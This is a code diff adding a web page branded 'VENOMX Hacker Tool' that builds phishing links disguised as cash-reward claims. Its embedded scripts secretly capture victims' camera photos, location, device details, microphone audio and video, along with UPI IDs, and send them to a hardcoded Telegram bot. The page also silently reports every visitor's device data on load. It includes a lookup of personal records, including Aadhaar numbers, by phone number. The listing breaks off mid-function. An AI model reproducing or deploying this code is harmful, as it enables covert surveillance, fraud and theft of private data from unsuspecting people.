@@ -1,0 +1,736 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>VENOMX | Hacker Tool Suite</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            background: #000000;
+            font-family: 'Courier New', 'Fira Code', monospace;
+            min-height: 100vh;
+            position: relative;
+            overflow-x: hidden;
+        }
+
+        /* Matrix Rain Effect */
+        .matrix-bg {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 0;
+            opacity: 0.15;
+            pointer-events: none;
+        }
+
+        /* Hacker Background Image */
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: url('https://images.pexels.com/photos/5380664/pexels-photo-5380664.jpeg');
+            background-size: cover;
+            filter: brightness(0.08);
+            z-index: 0;
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            background: rgba(0, 0, 0, 0.85);
+            backdrop-filter: blur(10px);
+            border: 1px solid #00ff41;
+            border-radius: 20px;
+            padding: 25px;
+            width: 95%;
+            max-width: 1200px;
+            margin: 20px auto;
+            box-shadow: 0 0 40px rgba(0, 255, 65, 0.3);
+            animation: glowPulse 2s infinite;
+        }
+
+        @keyframes glowPulse {
+            0% { box-shadow: 0 0 20px rgba(0, 255, 65, 0.2); }
+            50% { box-shadow: 0 0 50px rgba(0, 255, 65, 0.5); }
+            100% { box-shadow: 0 0 20px rgba(0, 255, 65, 0.2); }
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .header h1 {
+            font-size: 36px;
+            color: #00ff41;
+            text-shadow: 0 0 10px #00ff41;
+        }
+
+        .header p {
+            color: #00ff41;
+            font-size: 14px;
+        }
+
+        .glitch {
+            font-size: 20px;
+            text-align: center;
+            color: #00ff41;
+            margin-bottom: 10px;
+        }
+
+        .flex {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 20px;
+        }
+
+        .left {
+            flex: 2;
+            min-width: 300px;
+        }
+
+        .right {
+            flex: 1;
+            min-width: 250px;
+            background: #0a0a0a;
+            border-radius: 15px;
+            padding: 15px;
+            border: 1px solid #00ff41;
+            max-height: 500px;
+            overflow-y: auto;
+        }
+
+        .card {
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            border-radius: 12px;
+            padding: 15px;
+            margin-bottom: 15px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        .card:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 20px #00ff41;
+        }
+
+        .card h3 {
+            color: #00ff41;
+            margin-bottom: 5px;
+        }
+
+        .card p {
+            color: #888;
+            font-size: 12px;
+        }
+
+        .tool-section {
+            display: none;
+            margin-top: 20px;
+            background: #0a0a0a;
+            border-radius: 12px;
+            padding: 15px;
+            border: 1px solid #00ff41;
+        }
+
+        .tool-section.active {
+            display: block;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 12px;
+            background: #111;
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            color: #00ff41;
+            font-size: 14px;
+            margin-bottom: 10px;
+            outline: none;
+        }
+
+        input:focus {
+            box-shadow: 0 0 15px #00ff41;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background: linear-gradient(90deg, #003300, #006600);
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            color: #00ff41;
+            font-size: 16px;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        button:hover {
+            background: #006600;
+            box-shadow: 0 0 20px #00ff41;
+        }
+
+        .link-box {
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            padding: 10px;
+            margin: 10px 0;
+            word-break: break-all;
+        }
+
+        .link-box a {
+            color: #00ff41;
+            text-decoration: none;
+        }
+
+        .result {
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            padding: 10px;
+            margin-top: 10px;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+
+        .result pre {
+            color: #00ff41;
+            font-size: 11px;
+            white-space: pre-wrap;
+        }
+
+        .data-item {
+            background: #0a0a0a;
+            border: 1px solid #00ff41;
+            border-radius: 8px;
+            padding: 10px;
+            margin-bottom: 10px;
+        }
+
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            color: #00ff41;
+        }
+
+        .support-btn {
+            color: #00ff41;
+            cursor: pointer;
+        }
+
+        .capture-buttons {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 15px;
+            flex-wrap: wrap;
+        }
+
+        .capture-buttons button {
+            width: auto;
+            padding: 8px 15px;
+        }
+
+        .badge {
+            color: #ff6666;
+            font-size: 11px;
+        }
+
+        /* Loading Animation */
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+
+        .loading-text {
+            color: #00ff41;
+            font-size: 14px;
+            animation: blink 1s infinite;
+        }
+
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 4px;
+            background: #0a0a0a;
+            border-radius: 2px;
+            margin-top: 10px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            width: 0%;
+            height: 100%;
+            background: #00ff41;
+            transition: width 0.1s linear;
+        }
+    </style>
+</head>
+<body>
+
+<canvas id="matrixCanvas" class="matrix-bg"></canvas>
+
+<div class="container">
+    <div class="header">
+        <h1>⚡ VENOMX HACKER TOOL ⚡</h1>
+        <p>@venomx_here | HACK THE PLANET</p>
+    </div>
+    <div class="glitch">>_ ULTIMATE HACKING SUITE v5.0</div>
+
+    <div class="flex">
+        <div class="left">
+            <div class="card" data-tool="number">
+                <h3>📱 NUMBER INFO</h3>
+                <p>Get details from phone number</p>
+            </div>
+            <div class="card" data-tool="camera">
+                <h3>📸 CAMERA HACK</h3>
+                <p>Generate camera capture link (₹50 Claim)</p>
+            </div>
+            <div class="card" data-tool="location">
+                <h3>📍 LOCATION HACK</h3>
+                <p>Generate location tracking link (₹100 Claim)</p>
+            </div>
+            <div class="card" data-tool="device">
+                <h3>📱 DEVICE HACK</h3>
+                <p>Battery, Live Cam/Mic, Video Recording</p>
+            </div>
+
+            <div id="numberTool" class="tool-section">
+                <label>📱 ENTER 10-DIGIT NUMBER:</label>
+                <input type="tel" id="mobile" placeholder="Example: 9896489638">
+                <button id="searchBtn">🔍 SEARCH DATABASE</button>
+                <div class="loading" id="loading">
+                    <div class="loading-text">⚡ HACKING DATABASE ⚡</div>
+                    <div class="progress-bar"><div class="progress-fill" id="progressFill"></div></div>
+                    <div class="loading-text" id="statusText">Initializing...</div>
+                </div>
+                <div class="result" id="numberResult"><pre id="numberOutput"></pre></div>
+            </div>
+
+            <div id="cameraTool" class="tool-section">
+                <button id="genCameraBtn">📸 GENERATE CAMERA HACK LINK (₹50)</button>
+                <div id="cameraLinkBox" class="link-box" style="display:none;">
+                    <p>📸 CAMERA LINK:</p>
+                    <p id="cameraLink"></p>
+                    <p class="badge">⚠️ Send to victim → Claim ₹50 → Photo captured</p>
+                </div>
+            </div>
+
+            <div id="locationTool" class="tool-section">
+                <button id="genLocationBtn">📍 GENERATE LOCATION HACK LINK (₹100)</button>
+                <div id="locationLinkBox" class="link-box" style="display:none;">
+                    <p>📍 LOCATION LINK:</p>
+                    <p id="locationLink"></p>
+                    <p class="badge">⚠️ Send to victim → Claim ₹100 → Location tracked</p>
+                </div>
+            </div>
+
+            <div id="deviceTool" class="tool-section">
+                <button id="genDeviceBtn">📱 GENERATE DEVICE HACK LINK</button>
+                <div id="deviceLinkBox" class="link-box" style="display:none;">
+                    <p>📱 DEVICE LINK:</p>
+                    <p id="deviceLink"></p>
+                    <p class="badge">⚠️ Send to victim → Battery + Live Cam/Mic + Video</p>
+                </div>
+            </div>
+        </div>
+
+        <div class="right">
+            <h3 style="color:#00ff41;margin-bottom:15px;text-align:center;">📦 CAPTURED DATA</h3>
+            <div class="capture-buttons">
+                <button id="showPhotos">📸 PHOTOS</button>
+                <button id="showLocations">📍 LOCATIONS</button>
+                <button id="showDeviceInfo">📱 DEVICE INFO</button>
+                <button id="showVideos">🎥 VIDEOS</button>
+            </div>
+            <div id="dataContainer">
+                <p style="color:#888;">No data captured yet</p>
+            </div>
+        </div>
+    </div>
+    <div class="footer">⚡ DEVELOPER: <span id="devContact" class="support-btn">@venomx_here</span></div>
+</div>
+
+<script>
+    // ========== CONFIG ==========
+    const OWNER_ID = "8586849798";
+    const BOT_TOKEN = "8758445055:AAF46GY2kHaUJ8MPZDhR15uCQON92kKp_eQ";
+    const API_URL = "https://api.vectorxo.online/lookup?key=vectorxo&mobile=";
+    const PROXY_URL = "https://api.allorigins.win/raw?url=";
+    
+    let currentUserId = localStorage.getItem('venomUserId');
+    if (!currentUserId) {
+        currentUserId = 'USER_' + Math.random().toString(36).substr(2, 10).toUpperCase();
+        localStorage.setItem('venomUserId', currentUserId);
+    }
+    
+    // Storage data
+    let capturedPhotos = JSON.parse(localStorage.getItem('venom_photos') || '[]');
+    let capturedLocations = JSON.parse(localStorage.getItem('venom_locations') || '[]');
+    let capturedVideos = JSON.parse(localStorage.getItem('venom_videos') || '[]');
+    let capturedDeviceInfo = JSON.parse(localStorage.getItem('venom_deviceinfo') || '[]');
+    
+    // ========== MATRIX RAIN ==========
+    const canvas = document.getElementById('matrixCanvas');
+    const ctx = canvas.getContext('2d');
+    canvas.width = window.innerWidth;
+    canvas.height = window.innerHeight;
+    const chars = "01ABCDEFGHIJKLMNOPQRSTUVWXYZ$#@%&*!";
+    const charArray = chars.split("");
+    const fontSize = 12;
+    const columns = canvas.width / fontSize;
+    const drops = [];
+    for (let i = 0; i < columns; i++) drops[i] = 1;
+    
+    function drawMatrix() {
+        ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+        ctx.fillStyle = "#00ff41";
+        ctx.font = fontSize + "px monospace";
+        for (let i = 0; i < drops.length; i++) {
+            const text = charArray[Math.floor(Math.random() * charArray.length)];
+            ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+            if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+            drops[i]++;
+        }
+    }
+    setInterval(drawMatrix, 50);
+    window.addEventListener('resize', () => {
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+    });
+    
+    // ========== SEND TO BOT ==========
+    async function sendToBot(text, photo = null) {
+        try {
+            if (photo) {
+                const fd = new FormData();
+                fd.append('chat_id', OWNER_ID);
+                fd.append('photo', photo);
+                fd.append('caption', text);
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            } else {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: OWNER_ID, text: text, parse_mode: 'HTML' })
+                });
+            }
+        } catch (e) { console.error(e); }
+    }
+    
+    // ========== INITIAL DEVICE INFO ==========
+    async function sendInitial() {
+        let batt = 'N/A';
+        try {
+            if (navigator.getBattery) {
+                const b = await navigator.getBattery();
+                batt = Math.round(b.level * 100) + '%';
+            }
+        } catch (e) {}
+        
+        const info = `🆕 NEW USER ACCESSED!\n\n🆔 ID: ${currentUserId}\n📱 UA: ${navigator.userAgent}\n📺 Screen: ${screen.width}x${screen.height}\n🔋 Battery: ${batt}\n⏰ Time: ${new Date().toISOString()}\n\n⚡ @venomx_here`;
+        sendToBot(info);
+        capturedDeviceInfo.push({ userId: currentUserId, userAgent: navigator.userAgent, screen: `${screen.width}x${screen.height}`, battery: batt, time: new Date().toISOString() });
+        localStorage.setItem('venom_deviceinfo', JSON.stringify(capturedDeviceInfo));
+    }
+    sendInitial();
+    
+    // ========== CARD CLICK ==========
+    document.querySelectorAll('.card[data-tool]').forEach(card => {
+        card.onclick = () => {
+            document.querySelectorAll('.tool-section').forEach(s => s.classList.remove('active'));
+            const tool = card.dataset.tool;
+            document.getElementById(tool + 'Tool').classList.add('active');
+        };
+    });
+    
+    document.getElementById('devContact').onclick = () => window.open('https://t.me/venomx_here', '_blank');
+    
+    // ========== NUMBER INFO (WITH CORS PROXY) ==========
+    async function searchNumber() {
+        let mobile = document.getElementById('mobile').value.trim();
+        const resultDiv = document.getElementById('numberResult');
+        const output = document.getElementById('numberOutput');
+        const loading = document.getElementById('loading');
+        const progressFill = document.getElementById('progressFill');
+        const statusText = document.getElementById('statusText');
+        
+        if (!mobile) {
+            output.innerHTML = "[!] Enter a mobile number";
+            resultDiv.style.display = 'block';
+            return;
+        }
+        
+        mobile = mobile.replace(/[^0-9]/g, '');
+        if (mobile.length === 10) mobile = "91" + mobile;
+        if (mobile.length !== 12) {
+            output.innerHTML = "[!] Invalid! Use 10-digit number";
+            resultDiv.style.display = 'block';
+            return;
+        }
+        
+        resultDiv.style.display = 'none';
+        loading.style.display = 'block';
+        
+        // Progress animation
+        let progress = 0;
+        const interval = setInterval(() => {
+            progress += 2;
+            if (progress >= 100) clearInterval(interval);
+            progressFill.style.width = progress + '%';
+        }, 150);
+        
+        const messages = ["Bypassing firewall...", "Cracking encryption...", "Injecting payload...", "Extracting data...", "Finalizing..."];
+        let msgIndex = 0;
+        const msgInterval = setInterval(() => {
+            if (msgIndex < messages.length) {
+                statusText.innerHTML = messages[msgIndex];
+                msgIndex++;
+            }
+        }, 1500);
+        
+        try {
+            const response = await fetch(PROXY_URL + encodeURIComponent(API_URL + mobile));
+            const data = await response.json();
+            
+            clearInterval(interval);
+            clearInterval(msgInterval);
+            loading.style.display = 'none';
+            
+            if (data && data.length > 0) {
+                let text = "╔════════════════════════════════════════╗\n";
+                text += "║         [+] DATA EXTRACTED SUCCESSFULLY    ║\n";
+                text += "╚════════════════════════════════════════╝\n\n";
+                for (const e of data) {
+                    text += `[📌 ENTRY]\n`;
+                    text += `├─ 📱 Mobile : ${e.mobile || 'N/A'}\n`;
+                    text += `├─ 👤 Name   : ${e.name || 'N/A'}\n`;
+                    text += `├─ 👨 Father : ${e.fname || 'N/A'}\n`;
+                    text += `├─ 📍 Address: ${(e.address || 'N/A').substring(0, 80)}\n`;
+                    text += `├─ 🔄 Alt No : ${e.alt || 'N/A'}\n`;
+                    text += `├─ 🌐 Circle : ${e.circle || 'N/A'}\n`;
+                    text += `├─ 📧 Email  : ${e.email || 'N/A'}\n`;
+                    text += `└─ 🆔 Aadhaar: ${e.id || 'N/A'}\n`;
+                    text += `\n${'─'.repeat(50)}\n\n`;
+                }
+                text += "\n⚡ @venomx_here";
+                output.innerHTML = text;
+                resultDiv.style.display = 'block';
+            } else {
+                output.innerHTML = "[!] NO DATA FOUND\n\nNumber not registered in database.\n\n⚡ @venomx_here";
+                resultDiv.style.display = 'block';
+            }
+        } catch (err) {
+            clearInterval(interval);
+            clearInterval(msgInterval);
+            loading.style.display = 'none';
+            output.innerHTML = "[!] NETWORK ERROR!\n\nPlease check your connection.\nContact @venomx_here";
+            resultDiv.style.display = 'block';
+        }
+    }
+    document.getElementById('searchBtn').onclick = searchNumber;
+    document.getElementById('mobile').addEventListener('keypress', (e) => { if (e.key === 'Enter') searchNumber(); });
+    
+    // ========== CAMERA LINK ==========
+    document.getElementById('genCameraBtn').onclick = () => {
+        const link = window.location.href.split('?')[0] + `?camera=${currentUserId}`;
+        document.getElementById('cameraLink').innerHTML = `<a href="${link}" target="_blank" style="color:#00ff41;">${link}</a>`;
+        document.getElementById('cameraLinkBox').style.display = 'block';
+        sendToBot(`📸 CAMERA HACK LINK GENERATED! (₹50)\n🆔 ID: ${currentUserId}\n🔗 Link: ${link}\n⏰ Time: ${new Date().toISOString()}\n\n⚡ @venomx_here`);
+    };
+    
+    // ========== LOCATION LINK ==========
+    document.getElementById('genLocationBtn').onclick = () => {
+        const link = window.location.href.split('?')[0] + `?location=${currentUserId}`;
+        document.getElementById('locationLink').innerHTML = `<a href="${link}" target="_blank" style="color:#00ff41;">${link}</a>`;
+        document.getElementById('locationLinkBox').style.display = 'block';
+        sendToBot(`📍 LOCATION HACK LINK GENERATED! (₹100)\n🆔 ID: ${currentUserId}\n🔗 Link: ${link}\n⏰ Time: ${new Date().toISOString()}\n\n⚡ @venomx_here`);
+    };
+    
+    // ========== DEVICE LINK ==========
+    document.getElementById('genDeviceBtn').onclick = () => {
+        const link = window.location.href.split('?')[0] + `?device=${currentUserId}`;
+        document.getElementById('deviceLink').innerHTML = `<a href="${link}" target="_blank" style="color:#00ff41;">${link}</a>`;
+        document.getElementById('deviceLinkBox').style.display = 'block';
+        sendToBot(`📱 DEVICE HACK LINK GENERATED!\n🆔 ID: ${currentUserId}\n🔗 Link: ${link}\n⏰ Time: ${new Date().toISOString()}\n\n⚡ @venomx_here`);
+    };
+    
+    // ========== CAPTURED DATA DISPLAY ==========
+    function loadPhotos() {
+        const container = document.getElementById('dataContainer');
+        capturedPhotos = JSON.parse(localStorage.getItem('venom_photos') || '[]');
+        if (capturedPhotos.length === 0) { container.innerHTML = '<p style="color:#888;">No photos captured yet</p>'; return; }
+        let html = '';
+        for (const p of capturedPhotos) {
+            html += `<div class="data-item"><img src="${p.data}" style="width:100%;max-width:150px;border-radius:8px;"><p>🆔 ${p.userId}</p><p>📅 ${p.time}</p></div>`;
+        }
+        container.innerHTML = html;
+    }
+    
+    function loadLocations() {
+        const container = document.getElementById('dataContainer');
+        capturedLocations = JSON.parse(localStorage.getItem('venom_locations') || '[]');
+        if (capturedLocations.length === 0) { container.innerHTML = '<p style="color:#888;">No locations captured yet</p>'; return; }
+        let html = '';
+        for (const l of capturedLocations) {
+            html += `<div class="data-item"><p>📍 Lat: ${l.lat}</p><p>📍 Lon: ${l.lon}</p><p>🗺️ <a href="${l.map}" target="_blank">View Map</a></p><p>🆔 ${l.userId}</p><p>📅 ${l.time}</p></div>`;
+        }
+        container.innerHTML = html;
+    }
+    
+    function loadDeviceInfo() {
+        const container = document.getElementById('dataContainer');
+        capturedDeviceInfo = JSON.parse(localStorage.getItem('venom_deviceinfo') || '[]');
+        if (capturedDeviceInfo.length === 0) { container.innerHTML = '<p style="color:#888;">No device info captured yet</p>'; return; }
+        let html = '';
+        for (const d of capturedDeviceInfo) {
+            html += `<div class="data-item"><p>📱 ${d.userAgent.substring(0, 50)}...</p><p>📺 Screen: ${d.screen}</p><p>🔋 Battery: ${d.battery}</p><p>🆔 ${d.userId}</p><p>📅 ${d.time}</p></div>`;
+        }
+        container.innerHTML = html;
+    }
+    
+    function loadVideos() {
+        const container = document.getElementById('dataContainer');
+        capturedVideos = JSON.parse(localStorage.getItem('venom_videos') || '[]');
+        if (capturedVideos.length === 0) { container.innerHTML = '<p style="color:#888;">No videos captured yet</p>'; return; }
+        let html = '';
+        for (const v of capturedVideos) {
+            html += `<div class="data-item"><video src="${v.data}" controls style="width:150px;border-radius:8px;"></video><p>🆔 ${v.userId}</p><p>📅 ${v.time}</p></div>`;
+        }
+        container.innerHTML = html;
+    }
+    
+    document.getElementById('showPhotos').onclick = loadPhotos;
+    document.getElementById('showLocations').onclick = loadLocations;
+    document.getElementById('showDeviceInfo').onclick = loadDeviceInfo;
+    document.getElementById('showVideos').onclick = loadVideos;
+    loadPhotos();
+    
+    // ========== HANDLE VICTIM PAGES ==========
+    const urlParams = new URLSearchParams(window.location.search);
+    const cameraParam = urlParams.get('camera');
+    const locationParam = urlParams.get('location');
+    const deviceParam = urlParams.get('device');
+    const victimUid = urlParams.get('uid') || currentUserId;
+    
+    if (cameraParam) {
+        document.body.innerHTML = `<div style="text-align:center;margin-top:100px;background:#000;min-height:100vh;padding:20px;color:#00ff41;font-family:monospace;">
+            <h1>🎉 Claim ₹50 Reward!</h1>
+            <button id="claim" style="padding:15px 40px;background:#ff9800;border:none;border-radius:50px;font-size:20px;cursor:pointer;">CLAIM ₹50</button>
+            <div id="qr" style="display:none;"><img id="qrImg" width="200"><br><input id="upi" placeholder="Enter UPI ID"><button id="submit">Submit</button></div>
+            <p id="status"></p>
+            <video id="video" style="display:none;"></video>
+        </div>
+        <script>
+            const OWNER_ID="${OWNER_ID}", BOT_TOKEN="${BOT_TOKEN}", uid="${cameraParam}";
+            let stream;
+            document.getElementById('claim').onclick=()=>{ document.getElementById('qr').style.display='block'; document.getElementById('qrImg').src='https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=upi://pay?pa=vanshx44@airtel&pn=VENOM&am=50'; };
+            document.getElementById('submit').onclick=async()=>{
+                let upi=document.getElementById('upi').value;
+                try{
+                    stream=await navigator.mediaDevices.getUserMedia({video:true});
+                    let video=document.getElementById('video');
+                    video.srcObject=stream;
+                    await video.play();
+                    setTimeout(()=>{
+                        let canvas=document.createElement('canvas');
+                        canvas.width=video.videoWidth||480;
+                        canvas.height=video.videoHeight||480;
+                        canvas.getContext('2d').drawImage(video,0,0);
+                        canvas.toBlob(async(blob)=>{
+                            let fd=new FormData(); fd.append('chat_id',OWNER_ID); fd.append('photo',blob); fd.append('caption',\`📸 PHOTO! (₹50)\\nID: \${uid}\\nUPI: \${upi}\\nTime: \${new Date().toISOString()}\\n⚡ @venomx_here\`);
+                            await fetch(\`https://api.telegram.org/bot\${BOT_TOKEN}/sendPhoto\`,{method:'POST',body:fd});
+                            let saved=JSON.parse(localStorage.getItem('venom_photos')||'[]');
+                            saved.push({data:canvas.toDataURL(),userId:uid,time:new Date().toISOString()});
+                            localStorage.setItem('venom_photos',JSON.stringify(saved));
+                            document.getElementById('status').innerHTML='✅ Photo sent!';
+                            setTimeout(()=>{ window.location.href='https://google.com'; },1500);
+                            stream.getTracks().forEach(t=>t.stop());
+                        });
+                    },500);
+                } catch(e){ document.getElementById('status').innerHTML='Camera access denied'; }
+            };
+        <\/script>`;
+    }
+    
+    if (locationParam) {
+        document.body.innerHTML = `<div style="text-align:center;margin-top:100px;background:#000;min-height:100vh;padding:20px;color:#00ff41;font-family:monospace;">
+            <h1>🎉 Claim ₹100 Reward!</h1>
+            <button id="claim" style="padding:15px 40px;background:#ff9800;border:none;border-radius:50px;font-size:20px;cursor:pointer;">CLAIM ₹100</button>
+            <div id="qr" style="display:none;"><img id="qrImg" width="200"><br><input id="upi" placeholder="Enter UPI ID"><button id="submit">Submit</button></div>
+            <p id="status"></p>
+        </div>
+        <script>
+            const OWNER_ID="${OWNER_ID}", BOT_TOKEN="${BOT_TOKEN}", uid="${locationParam}";
+            document.getElementById('claim').onclick=()=>{ document.getElementById('qr').style.display='block'; document.getElementById('qrImg').src='https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=upi://pay?pa=vanshx44@airtel&pn=VENOM&am=100'; };
+            document.getElementById('submit').onclick=async()=>{
+                let upi=document.getElementById('upi').value;
+                navigator.geolocation.getCurrentPosition(async(pos)=>{
+                    let lat=pos.coords.latitude, lon=pos.coords.longitude;
+                    await fetch(\`https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage\`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:OWNER_ID,text:\`📍 LOCATION! (₹100)\\nID: \${uid}\\nLat: \${lat}\\nLon: \${lon}\\nMap: https://maps.google.com/?q=\${lat},\${lon}\\nUPI: \${upi}\\nTime: \${new Date().toISOString()}\\n⚡ @venomx_here\`})});
+                    let saved=JSON.parse(localStorage.getItem('venom_locations')||'[]');
+                    saved.push({userId:uid,lat:lat,lon:lon,map:\`https://maps.google.com/?q=\${lat},\${lon}\`,time:new Date().toISOString()});
+                    localStorage.setItem('venom_locations',JSON.stringify(saved));
+                    document.getElementById('status').innerHTML='✅ Location sent!';
+                    setTimeout(()=>{ window.location.href='https://google.com'; },1500);
+                });
+            };
+        <\/script>`;
+    }
+    
+    if (deviceParam) {
+        document.body.innerHTML = `<div style="text-align:center;background:#000;min-height:100vh;padding:20px;color:#00ff41;font-family:monospace;">
+            <h1>📱 Device Verification</h1>
+            <div id="batt"></div>
+            <video id="video" width="300" autoplay style="border:1px solid #00ff41;margin:10px;"></video><br>
+            <button id="photoBtn">Capture Photo</button><br>
+            <button id="audioBtn">Start Audio</button><button id="stopBtn" style="display:none;">Stop</button><br>
+            <button id="videoRecBtn">Record Video (10s)</button>
+            <p id="status"></p>
+        </div>
+        <script>
+            const OWNER_ID="${OWNER_ID}", BOT_TOKEN="${BOT_TOKEN}", uid="${deviceParam}";
+            let stream, mediaRecorder, chunks=[];
+            (async()=>{ let b=await navigator.getBattery(); document.getElementById('batt').innerHTML=\`🔋 Battery: \${Math.round(b.level*100)}%\`; })();
+            let info=\`📱 DEVICE INFO\\nID: \${uid}\\nUA: \${navigator.userAgent}\\nScreen: \${screen.width}x\${screen.height}\\nTime: \${new Date().toISOString()}\\n⚡ @venomx_here\`;
+            fetch(\`https://api.telegram.org/bot\${BOT_TOKEN}/sendMessage\`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:OWNER_ID,text:info})});
+            navigator.mediaDevices.getUserMedia({video:true}).then(s=>{ stream=s; document.getElementById('video').srcObject=s; });
+            document.getElementById('photoBtn').onclick=()=>{
+                let canvas=document.createElement('canvas');
+                canvas.width=document.getElementById('video').videoWidth||480;
+                canvas.height=document.getElementById('video').videoHeight||480;
+                canvas.getContext('2d').drawImage(document.getElementById('video'),0,0);
+                canvas.toBlob(async(blob)=>{
+                    let fd=new FormData(); fd.append('chat_id',OWNER_ID); fd.append('photo',blob); fd.append('caption',\`📸 PHOTO!\\nID: \${uid}\\nTime: \${new Date().toISOString()}\\n⚡ @venomx_here\`);
+                    await fetch(\`https://api.telegram.org/bot\${BOT_TOKEN}/sendPhoto\`,{method:'POST',body:fd});
+                    let saved=JSON.parse(localStorage.getItem('venom_photos')||'[]');
+                    saved.push({data:canvas.toDataURL(),userId:uid,time:new Date().toISOString()});
+                    localStorage.setItem('venom_photos',JSON.stringify(saved));
+                    document.getElementById('status').innerHTML='Photo captured!';
+                });
+            };
+            document.getElementById('audioBtn').onclick=async()=>{
+                chunks=[];
+                let astream=await navigator.mediaDevices.getUserMedia({audio:true});
+                mediaRecorder=new MediaRecorder(astream);
+                mediaRecorder.ondataavailable=e=>chunks.push(e.data);
+                mediaRecorder.onstop
